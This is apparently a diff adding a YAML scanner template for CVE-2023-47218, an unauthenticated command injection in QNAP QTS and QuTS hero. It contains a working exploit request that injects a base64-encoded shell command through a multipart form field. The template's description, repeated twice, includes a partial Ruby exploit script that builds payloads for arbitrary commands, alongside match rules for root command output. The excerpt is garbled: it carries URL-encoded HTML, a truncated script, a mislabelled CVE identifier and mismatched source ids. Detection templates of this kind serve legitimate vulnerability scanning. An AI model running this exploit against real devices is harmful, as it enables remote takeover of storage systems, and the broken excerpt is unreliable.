@@ -1,0 +1,167 @@
+Id:
+VulnIde: 'vuln-Tss-6021'
+Name: 'QTS、QuTS 英雄、QuTScloud (CVE-2023-47218)'
+CVEId: 'CVE-2023-47218'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/cgi-bin/quick/quick.cgi?func=switch_os&todo=uploaf_firmware_image'
+    Headers: |-
+      User-Agent: Mozilla Macintosh
+      Accept: */*
+      Content-Type: multipart/form-data;boundary="avssqwfz"
+    PostData: |-
+      --avssqwfz
+      Content-Disposition: form-data; xxpcscma="field2"; zczqildp="%22$($(echo -n aWQ=|base64 -d)>a)%22"
+      Content-Type: text/plain
+      skfqduny
+      --avssqwfz–
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】QTS、QuTS 英雄、QuTScloud (CVE-2023-47218)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2023-47218%3C/h1%3E
+  %3Cp%3EUTE-2023-47218：QNAP QTS和QuTS Hero未经验证的命令注入（FixED）%3C/p%3E
+  %3Cp%3EPOC #%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /cgi-bin/quick/quick.cgi?func=switch_os&todo=uploaf_firmware_image HTTP/1.1
+  Host: 192.168.86.42:8080
+  User-Agent: Mozilla Macintosh
+  Accept: */*
+  Content-Length: 164
+  Content-Type: multipart/form-data;boundary="avssqwfz"
+  --avssqwfz
+  Content-Disposition: form-data; xxpcscma="field2"; zczqildp="%22$($(echo -n aWQ=|base64 -d)>a)%22"
+  Content-Type: text/plain
+  skfqduny
+  --avssqwfz–
+  %3C/pre%3E
+  %3Ch3%3EEXP%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Erequire 'optparse'
+  require 'base64'
+  require 'socket' 
+  def log(txt)
+   $stdout.puts txt
+  end
+  def rand_string(len)
+   (0...len).map {'a'.ord + rand(26)}.pack('C*')
+  end
+  def send_http_data(ip, port, data)
+   s = TCPSocket.open(ip, port)
+   s.write(data)
+   result = ''
+   while line = s.gets
+   result << line
+   end
+   s.close
+   return result
+  end
+  def hax_single_command(ip, port, cmd, read_output=true, output_file_name='a')
+   payload = "\"$($(echo -n #{Base64.strict_encode64(cmd)}|base64 -d)"
+   if read_output
+   payload << ">#{output_file_name}"
+   end
+   payload << ")\""
+   payloa
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11113）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111113
+  https://github.com/passwa11/CVE-2023-47218
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: QTS、QuTS 英雄、QuTScloud (CVE-2023-47218)
+    Description: |
+      【语料描述】QTS、QuTS 英雄、QuTScloud (CVE-2023-47218)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2023-47218%3C/h1%3E
+      %3Cp%3EUTE-2023-47218：QNAP QTS和QuTS Hero未经验证的命令注入（FixED）%3C/p%3E
+      %3Cp%3EPOC #%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /cgi-bin/quick/quick.cgi?func=switch_os&todo=uploaf_firmware_image HTTP/1.1
+      Host: 192.168.86.42:8080
+      User-Agent: Mozilla Macintosh
+      Accept: */*
+      Content-Length: 164
+      Content-Type: multipart/form-data;boundary="avssqwfz"
+      --avssqwfz
+      Content-Disposition: form-data; xxpcscma="field2"; zczqildp="%22$($(echo -n aWQ=|base64 -d)>a)%22"
+      Content-Type: text/plain
+      skfqduny
+      --avssqwfz–
+      %3C/pre%3E
+      %3Ch3%3EEXP%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Erequire 'optparse'
+      require 'base64'
+      require 'socket' 
+      def log(txt)
+       $stdout.puts txt
+      end
+      def rand_string(len)
+       (0...len).map {'a'.ord + rand(26)}.pack('C*')
+      end
+      def send_http_data(ip, port, data)
+       s = TCPSocket.open(ip, port)
+       s.write(data)
+       result = ''
+       while line = s.gets
+       result << line
+       end
+       s.close
+       return result
+      end
+      def hax_single_command(ip, port, cmd, read_output=true, output_file_name='a')
+       payload = "\"$($(echo -n #{Base64.strict_encode64(cmd)}|base64 -d)"
+       if read_output
+       payload << ">#{output_file_name}"
+       end
+       payload << ")\""
+       payloa
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11113）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11113)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11113). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
